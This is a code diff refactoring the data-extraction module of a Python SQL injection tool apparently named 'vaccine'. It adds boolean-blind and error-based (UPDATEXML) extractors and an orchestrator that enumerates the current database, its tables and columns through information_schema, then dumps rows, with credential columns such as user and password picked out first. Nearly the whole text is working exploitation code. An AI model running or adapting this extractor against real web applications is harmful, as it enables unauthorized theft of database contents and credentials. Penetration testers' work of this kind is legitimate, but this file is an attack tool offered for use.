@@ -1,4 +1,6 @@
 import logging
+import re
+from abc import ABC, abstractmethod
 from typing import Dict, Any, List
 
 from vaccine.core.fingerprint import FingerPrint
@@ -8,53 +10,82 @@ from vaccine.core.techniques.boolean import replace_parameter
 
 logger = logging.getLogger(__name__)
 
-class DataExtractor:
-    def __init__(self, parsed_url: dict, send_fn, baseline_fp, method: str, winning_template: str):
+
+class BaseExtractor(ABC):
+    """Abstract Base Class establishing the polymorphism contract for all extraction strategies."""
+    
+    def __init__(self, parsed_url: dict, send_fn, method: str, original_value: str, parameter_name: str, signature_payload: str):
         self.parsed_url = parsed_url
         self.send_fn = send_fn
-        self.baseline_fp = baseline_fp
         self.method = method
-        self.winning_template = winning_template
+        self.original_value = original_value
+        self.parameter_name = parameter_name
+        self.signature_payload = signature_payload
 
-    def _execute_probe(self, parameter_name: str, condition_string: str) -> bool:
-        """Sends an aligned injection payload and matches it against the baseline fingerprint."""
-        query_list = self.parsed_url.get("query", [])
-        original_value = next((val for key, val in query_list if key == parameter_name), "") or ""
+    @abstractmethod
+    def extract_data(self, sql_query: str) -> str:
+        """Must return the complete string value resolved from the target database."""
+        pass
+
+
+class BlindExtractor(BaseExtractor):
+    """Handles data exfiltration over Boolean-based Blind injection via dynamic Binary Searching."""
+    
+    def __init__(self, parsed_url: dict, send_fn, method: str, original_value: str, parameter_name: str, signature_payload: str, baseline_fp=None):
+        super().__init__(parsed_url, send_fn, method, original_value, parameter_name, signature_payload)
+        self.baseline_fp = baseline_fp
         
-        payload = self.winning_template.format(value=original_value, condition=condition_string)
-        probe_request = replace_parameter(self.parsed_url, parameter_name, payload)
+        if "1=1" in self.signature_payload:
+            self.template = self.signature_payload.replace("1=1", "{condition}")
+        else:
+            boundary = "'" if "'" in self.signature_payload else '"' if '"' in self.signature_payload else ""
+            self.template = f"{{value}}{boundary} AND {{condition}}-- -"
+
+        if "{value}" not in self.template:
+            self.template = self.template.replace(self.original_value, "{value}", 1)
+
+    def _execute_probe(self, condition_string: str) -> bool:
+        payload = self.template.format(value=self.original_value, condition=condition_string)
+        probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
         
         try:
             res = self.send_fn(probe_request, self.method)
-            res_fp = FingerPrint(res, original_value=original_value, injected_payload=payload)
+            res_fp = FingerPrint(res, original_value=self.original_value, injected_payload=payload)
+            
+            if self.baseline_fp is None:
+                return "First name:" in getattr(res, "text", "") or "Surname:" in getattr(res, "text", "")
+                
             comparison = comparator(res_fp, self.baseline_fp)
             return comparison.outcome == Outcomes.SAME  
         except ErrorException:
             return False
 
-    def verify_differential_logic(self, parameter_name: str) -> bool:
-        """Validates that TRUE and FALSE states match the detection behavior patterns."""
-        print("[*] Running pre-extraction sanity checks...")
-        true_state = self._execute_probe(parameter_name, "1=1")
-        false_state = self._execute_probe(parameter_name, "1=2")
+    def _extract_length(self, target_sql: str) -> int:
+        """Senior Fix: Use Binary Search to instantly find data lengths up to 500 characters."""
+        low = 1
+        high = 500
+        resolved_length = 0
         
-        if true_state and not false_state:
-            print("[+] Behavioral differential analysis: OK (True is TRUE, False is FALSE)")
-            return True
-        else:
-            print(f"[!] Warning: Signature mismatch detected (True path: {true_state}, False path: {false_state})")
-            return False
+        if self._execute_probe(f"(LENGTH(({target_sql}))=0)"):
+            return 0
+            
+        while low <= high:
+            mid = (low + high) // 2
+            if self._execute_probe(f"(LENGTH(({target_sql}))>{mid})"):
+                low = mid + 1
+            else:
+                high = mid - 1
+                resolved_length = mid
+                
+        if resolved_length > 0 and self._execute_probe(f"(LENGTH(({target_sql}))={resolved_length})"):
+            return resolved_length
+        return low if self._execute_probe(f"(LENGTH(({target_sql}))={low})") else 0
 
-    def extract_length(self, parameter_name: str, target_sql: str) -> int:
-        """Finds the string length generated by an internal subquery."""
-        for length in range(1, 60):
-            condition = f"(LENGTH(({target_sql}))={length})"
-            if self._execute_probe(parameter_name, condition):
-                return length
-        return 0
+    def extract_data(self, sql_query: str) -> str:
+        length = self._extract_length(sql_query)
+        if length == 0:
+            return ""
 
-    def extract_string(self, parameter_name: str, target_sql: str, length: int) -> str:
-        """Extracts text data efficiently using Binary Search."""
         extracted_str = ""
         for pos in range(1, length + 1):
             low = 32
@@ -63,9 +94,9 @@ class DataExtractor:
             
             while low <= high:
                 mid = (low + high) // 2
-                condition = f"(ASCII(SUBSTRING(({target_sql}),{pos},1))>{mid})"
+                condition = f"(ASCII(SUBSTRING(({sql_query}),{pos},1))>{mid})"
                 
-                if self._execute_probe(parameter_name, condition):
+                if self._execute_probe(condition):
                     low = mid + 1
                     char_ascii = low
                 else:
@@ -79,148 +110,223 @@ class DataExtractor:
         print() 
         return extracted_str
 
-    def run_full_dump(self, parameter_name: str) -> str:
-        """Coordinates the sequential multi-stage database extraction workflow."""
-        output_buffer = []
-        
-        if not self.verify_differential_logic(parameter_name):
-            print("[!] Aborting extraction pipeline: Target state is unresponsive or unstable.")
-            return "Extraction failed during pre-check."
 
+
+class ErrorExtractor(BaseExtractor):
+    """Handles data exfiltration over Error-based SQL injection using updatexml extraction filters."""
+    
+    ERROR_PATTERNS = [
+        re.compile(r"XPATH syntax error:\s*'([^']+)'"),
+        re.compile(r"Duplicate entry '([\s\S]*?)1' for key")
+    ]
+
+    def __init__(self, parsed_url: dict, send_fn, method: str, original_value: str, parameter_name: str, signature_payload: str):
+        super().__init__(parsed_url, send_fn, method, original_value, parameter_name, signature_payload)
+        
+        self.boundary = ""
+        if "'" in self.signature_payload:
+            self.boundary = "'"
+        elif '"' in self.signature_payload:
+            self.boundary = '"'
+
+    def extract_data(self, sql_query: str) -> str:
+        """Injects an updatexml error payload and parses text out of the response."""
+        comment = " -- "
+        payload = f"{self.original_value}{self.boundary} AND UPDATEXML(1, CONCAT(':', ({sql_query})), 1){comment}"
+        
+        probe_request = replace_parameter(self.parsed_url, self.parameter_name, payload)
+        
+        try:
+            res = self.send_fn(probe_request, self.method)
+            response_text = getattr(res, "text", "") or getattr(res, "body", "") or str(res)
+            
+            for pattern in self.ERROR_PATTERNS:
+                match = pattern.search(response_text)
+                if match:
+                    extracted_value = match.group(1)
+                    if extracted_value.startswith(":"):
+                        extracted_value = extracted_value[1:]
+                    print(extracted_value)
+                    return extracted_value
+                
+        except ErrorException as e:
+            logger.debug(f"Error extraction exception tracking: {e}")
+            
+        return ""
+
+
+class OrchestratedDumper:
+    """Manages the master sequential multi-phase schema extraction loop using an explicit polymorphic extractor."""
+    
+    def __init__(self, extractor: BaseExtractor, parameter_name: str):
+        self.extractor = extractor
+        self.parameter_name = parameter_name
+
+    def run(self) -> str:
+        output_buffer = []
         print("\n[*] ===========================================")
         print("[*] STARTING ADVANCED DATA EXTRACTION PIPELINE")
         print("[*] ===========================================\n")
 
-        # -------------------------------------------------------------
-        # STEP 1: EXTRACT ALL ACCESSIBLE DATABASE NAMES
-        # -------------------------------------------------------------
-        print("[*] Phase 1: Enumerating all target databases...")
-        databases = []
-        db_row = 0
-        while True:
-            db_sql = f"SELECT schema_name FROM information_schema.schemata LIMIT {db_row},1"
-            db_len = self.extract_length(parameter_name, db_sql)
-            if db_len == 0:
-                break
+        print("[*] Enumerating active context target database...")
+        db_sql = "SELECT database()"
+        print("  [->] Target: ", end="", flush=True)
+        current_db = self.extractor.extract_data(db_sql)
+        
+        if not current_db:
+            print("[!] Extraction pipeline aborted: Failed to resolve database schema data indicators.")
+            return "Extraction failed."
             
-            print(f"  [->] Extracting database entry {db_row + 1}: ", end="", flush=True)
-            db_name = self.extract_string(parameter_name, db_sql, db_len)
-            databases.append(db_name)
-            db_row += 1
+        output_buffer.append(f"Database Context: {current_db}")
 
-        print(f"[+] Found Databases: {', '.join(databases)}\n")
-        output_buffer.append(f"Available Databases: {', '.join(databases)}\n")
-
-        # -------------------------------------------------------------
-        # STEP 2: TARGET CURRENT ACTIVE DATABASE FOR FULL TABLE DUMP
-        # -------------------------------------------------------------
-        current_db_sql = "SELECT database()"
-        current_db_len = self.extract_length(parameter_name, current_db_sql)
-        current_db = self.extract_string(parameter_name, current_db_sql, current_db_len)
-        print(f"[+] Active Scanning Context Target Database: {current_db}\n")
-        output_buffer.append(f"Target Database Context: {current_db}")
-
-        print(f"[*] Phase 2: Enumerating tables inside '{current_db}'...")
+        print(f"[*] Enumerating tables inside '{current_db}'...")
         tables = []
         table_row = 0
         while True:
             table_sql = f"SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT {table_row},1"
-            t_len = self.extract_length(parameter_name, table_sql)
-            if t_len == 0:
-                break
+            print(f"  [->] Table name {table_row + 1}: ", end="", flush=True)
+            table_name = self.extractor.extract_data(table_sql)
             
-            print(f"  [->] Extracting table name {table_row + 1}: ", end="", flush=True)
-            table_name = self.extract_string(parameter_name, table_sql, t_len)
+            if not table_name:
+                break
+                
             tables.append(table_name)
             table_row += 1
 
-        # -------------------------------------------------------------
-        # STEP 3: ENUMERATE COLUMNS AND DUMP DATA FOR EACH TABLE
-        # -------------------------------------------------------------
+
         for table in tables:
-            print(f"\n[*] Phase 3: Analyzing schema for table '{table}'...")
+            if table.lower() in ["information_schema", "performance_schema", "mysql", "sys"]:
+                continue
+                
+            print(f"\n[*] Analyzing structural column layout maps for table '{table}'...")
             output_buffer.append(f"\n--- Table: {table} ---")
             
             columns = []
             col_row = 0
             while True:
-                # Target the column schema information via hexadecimal string conversion or native strings
                 col_sql = f"SELECT column_name FROM information_schema.columns WHERE table_schema=database() AND table_name='{table}' LIMIT {col_row},1"
-                c_len = self.extract_length(parameter_name, col_sql)
-                if c_len == 0:
-                    break
+                print(f"    [->] Column attribute {col_row + 1}: ", end="", flush=True)
+                col_name = self.extractor.extract_data(col_sql)
                 
-                print(f"    [->] Extracting column attribute {col_row + 1}: ", end="", flush=True)
-                col_name = self.extract_string(parameter_name, col_sql, c_len)
+                if not col_name:
+                    break
+                    
                 columns.append(col_name)
                 col_row += 1
                 
-            print(f"  [+] Columns found: {', '.join(columns)}")
             output_buffer.append(f"Columns: {', '.join(columns)}")
 
-            if table.lower() in ["information_schema", "performance_schema", "mysql", "sys"]:
-                continue
-
-            # -------------------------------------------------------------
-            # STEP 4: COMPLETE RECORD DATA DUMP
-            # -------------------------------------------------------------
             print(f"[*] Phase 4: Dumping data entries out of '{table}'...")
             output_buffer.append("Data Entries:")
             
+            target_cols = list(columns)
+            if "user" in target_cols and "password" in target_cols:
+                target_cols = ["user", "password"]
+            elif "username" in target_cols and "password" in target_cols:
+                target_cols = ["username", "password"]
+                
             data_row = 0
             while True:
-                columns_concat = ",".join(columns)
-                dump_sql = f"SELECT CONCAT_WS(' || ', {columns_concat}) FROM {current_db}.{table} LIMIT {data_row},1"
-                
-                d_len = self.extract_length(parameter_name, dump_sql)
-                if d_len == 0:
-                    if data_row == 0:
-                        print("  [-] No records found inside table.")
-                        output_buffer.append("  (Empty Table)")
-                    break
+                if len(target_cols) > 1:
+                    concat_args = []
+                    for i, col in enumerate(target_cols):
+                        concat_args.append(col)
+                        if i < len(target_cols) - 1:
+                            concat_args.append("0x7c7c")
+                    dump_sql = f"SELECT CONCAT({','.join(concat_args)}) FROM {table} LIMIT {data_row},1"
+                else:
+                    dump_sql = f"SELECT {target_cols[0]} FROM {table} LIMIT {data_row},1"
                 
                 print(f"    [=>] Row {data_row + 1}: ", end="", flush=True)
-                record_dump = self.extract_string(parameter_name, dump_sql, d_len)
+                record_dump = self.extractor.extract_data(dump_sql)
+                
+                if not record_dump:
+                    if data_row == 0:
+                        print("  [-] No records found.")
+                        output_buffer.append("  (Empty Table)")
+                    break
+                    
                 output_buffer.append(f"  Row {data_row + 1}: {record_dump}")
                 data_row += 1
                 
-                if data_row >= 10:
-                    print("    [!] Reached record demonstration limit cap.")
+                if data_row >= 5:
                     break
                     
         return "\n".join(output_buffer)
 
-
 def run_extractor(target_url: dict, parameter_name: str, method: str, send_fn, finding) -> str:
-    """
-    Entry point that maps extraction loops back onto the exact baseline 
-    fingerprint objects captured during detection.
-    """
+    """Polymorphic factory endpoint entry point with absolute dynamic baseline calculations."""
     try:
         query_list = target_url.get("query", [])
         original_value = next((val for key, val in query_list if key == parameter_name), "") or ""
         
-        if finding.evidence and finding.evidence.true_vs_baseline:
-            baseline_fp = finding.evidence.true_vs_baseline.baseline_fp
+        if finding.technique_name == "boolean":
+            if finding.evidence and finding.evidence.true_vs_baseline:
+                baseline_fp = finding.evidence.true_vs_baseline.baseline_fp
+            else:
+                baseline_res = send_fn(target_url, method) 
+                baseline_fp = FingerPrint(baseline_res, original_value=original_value, injected_payload="")
+            
+            extractor_strategy = BlindExtractor(
+                parsed_url=target_url,
+                send_fn=send_fn,
+                method=method,
+                original_value=original_value,
+                parameter_name=parameter_name,
+                signature_payload=finding.payloads.true_payload,
+                baseline_fp=baseline_fp
+            )
+            
+        elif finding.technique_name == "error":
+            if hasattr(finding.payloads, "true_payload"):
+                winning_payload = finding.payloads.true_payload
+            elif isinstance(finding.payloads, list) and len(finding.payloads) > 0:
+                winning_payload = finding.payloads[0]
+            else:
+                winning_payload = str(finding.payloads)
+            
+            extractor_strategy = ErrorExtractor(
+                parsed_url=target_url,
+                send_fn=send_fn,
+                method=method,
+                original_value=original_value,
+                parameter_name=parameter_name,
+                signature_payload=winning_payload
+            )
+            
+            test_db = extractor_strategy.extract_data("SELECT database()")
+            if not test_db:
+                print("[!] Target system suppresses verbose errors. Swapping strategy to Blind Fallback...")
+                
+                boundary = "'" if "'" in winning_payload else '"' if '"' in winning_payload else ""
+                true_anchor_payload = f"{original_value}{boundary} AND 1=1-- -"
+                
+                builder_url = replace_parameter(target_url, parameter_name, true_anchor_payload)
+                baseline_res = send_fn(builder_url, method)
+                
+                baseline_fp = FingerPrint(
+                    baseline_res, 
+                    original_value=original_value, 
+                    injected_payload=true_anchor_payload
+                )
+                
+                extractor_strategy = BlindExtractor(
+                    parsed_url=target_url,
+                    send_fn=send_fn,
+                    method=method,
+                    original_value=original_value,
+                    parameter_name=parameter_name,
+                    signature_payload=true_anchor_payload,
+                    baseline_fp=baseline_fp
+                )
         else:
-            baseline_res = send_fn(target_url, method) 
-            baseline_fp = FingerPrint(baseline_res, original_value=original_value, injected_payload="")
-        
-        winning_payload = finding.payloads.true_payload
-        winning_template = winning_payload.replace("1=1", "{condition}")
-        if "{value}" not in winning_template:
-            winning_template = winning_template.replace(original_value, "{value}", 1)
+            print(f"[!] Target extraction strategy does not explicitly support: {finding.technique_name}")
+            return ""
+            
+        dumper = OrchestratedDumper(extractor=extractor_strategy, parameter_name=parameter_name)
+        return dumper.run()
 
     except Exception as e:
-        print(f"[!] Error building extraction baseline setup: {e}")
+        logger.exception("Extraction failure tracking error boundary state exception.")
+        print(f"[!] Error building active polymorphic extraction pipeline context: {e}")
         return ""
-    
-    extractor = DataExtractor(
-        parsed_url=target_url,
-        send_fn=send_fn,
-        baseline_fp=baseline_fp,
-        method=method,
-        winning_template=winning_template
-    )
-    
-    return extractor.run_full_dump(parameter_name)
